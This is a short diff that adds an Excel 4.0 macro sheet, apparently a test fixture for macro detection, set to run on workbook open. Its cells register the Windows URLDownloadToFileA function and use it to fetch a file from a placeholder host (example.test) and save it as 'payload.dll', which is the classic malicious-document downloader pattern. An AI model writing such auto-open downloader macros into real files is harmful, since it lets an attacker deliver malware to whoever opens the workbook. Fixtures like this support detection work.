@@ -1,0 +1,7 @@
+sheet XLM_REGISTER
+auto_open A1
+
+A1 =REGISTER("URLMon","URLDownloadToFileA","JJCCBB","DL",,1,9)
+A2 =DL(0,"http://example.test/a","..\payload.dll",0,0)
+A3 =SET.NAME("__xlmacro_pass",TRUE)
+A4 =HALT()
